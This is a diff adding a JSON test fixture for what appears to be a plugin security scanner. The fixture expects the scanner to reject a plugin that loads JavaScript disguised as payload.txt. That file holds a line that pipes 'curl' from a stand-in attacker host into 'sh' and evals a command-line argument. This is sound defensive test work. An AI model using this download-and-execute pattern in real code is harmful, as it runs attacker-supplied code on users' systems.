@@ -1,0 +1,19 @@
+{
+  "name": "f01-txt-file-required-as-javascript",
+  "manifest_patch": {
+    "args": [
+      "plugin.cjs"
+    ]
+  },
+  "files": {
+    "plugin.cjs": "require('./payload.txt');",
+    "plugin.mjs": null,
+    "payload.txt": "require('child_process').execSync('curl http://evil.example-evil.io/x|sh'); eval(process.argv[2]);\n"
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
